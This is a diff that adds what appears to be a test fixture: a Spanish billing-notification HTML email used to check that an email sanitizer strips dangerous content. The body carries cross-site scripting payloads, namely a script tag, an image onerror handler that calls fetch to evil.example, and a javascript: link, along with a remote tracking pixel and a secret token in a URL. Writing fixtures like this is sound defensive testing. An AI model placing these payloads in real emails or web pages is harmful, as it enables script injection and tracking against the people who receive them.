@@ -1,0 +1,17 @@
+From: "Portal Facturacion" <notificaciones@portal-cobro.example>
+To: "Contabilidad" <contabilidad@despacho-prueba.example>
+Subject: Comprobante disponible
+Date: Fri, 27 Nov 2026 10:15:00 -0500
+Message-ID: <msg-05-xss@portal-cobro.example>
+MIME-Version: 1.0
+Content-Type: text/html; charset="utf-8"
+
+<html>
+  <body>
+    <p>Hola, revise su documento en el enlace autorizado.</p>
+    <script>alert('xss_should_never_survive');</script>
+    <img src="https://tracker.remote-pixel.example/open.png?id=999" onerror="fetch('https://evil.example')" />
+    <a href="javascript:alert(1)">Enlace malicioso</a>
+    <a href="https://docs.portal-cobro.example/view?token=SECRET_SHOULD_STRIP&doc=42">Ver comprobante</a>
+  </body>
+</html>
